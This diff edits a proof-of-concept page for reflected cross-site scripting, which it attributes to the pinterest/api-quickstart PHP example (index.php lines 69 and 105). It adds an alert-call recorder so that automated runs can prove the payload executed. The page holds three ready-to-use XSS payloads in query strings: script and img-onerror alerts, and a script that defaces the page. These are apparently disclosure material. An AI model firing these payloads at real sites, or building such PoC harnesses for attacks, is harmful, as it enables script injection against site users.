@@ -84,6 +84,13 @@
  * Replicated here with URLSearchParams (decodes) + document.write (raw).
  */
 (function () {
+  /* Alert-call recorder: automation hosts auto-dismiss dialogs, so every
+   * alert() invocation is recorded (message preserved) before it fires.
+   * Human visitors still see the real dialog. window.__alerts = proof-of-call. */
+  window.__alerts = [];
+  var _origAlert = window.alert;
+  window.alert = function (m) { window.__alerts.push(String(m)); _origAlert.call(window, m); };
+
   var qs = new URLSearchParams(location.search);
   var code = qs.get('code');
   var state = qs.get('state');
@@ -124,7 +131,7 @@
     /* ---- Intro page (no code param): usage + pre-built PoC links ---- */
     var base = location.origin + location.pathname;
     var v1 = '?code=' + encodeURIComponent('<script>alert("XSS PWNED - pinterest/api-quickstart php/index.php L69")<\/script>');
-    var v2 = '?code=abc&state=' + encodeURIComponent('<img src=x onerror=alert("XSS PWNED - L105 state-mismatch branch")>');
+    var v2 = '?code=abc&state=' + encodeURIComponent('<img src=x onerror="alert(\'XSS PWNED - L105 state-mismatch branch\')">');
     var v3 = '?code=' + encodeURIComponent('<script>document.body.style.background=\'#ff0033\';document.body.innerHTML=\'<h1>&#9889; XSS EXECUTED &#9889; on \'+document.domain+\'</h1>\';document.title=\'PWNED-XSS\';<\/script>');
     W('<div class="card"><h2>Live PoC links (click one)</h2>');
     W('<p><b>Vector 1 &mdash; L69 <code>echo $_GET[\'code\']</code> (unconditional):</b>');
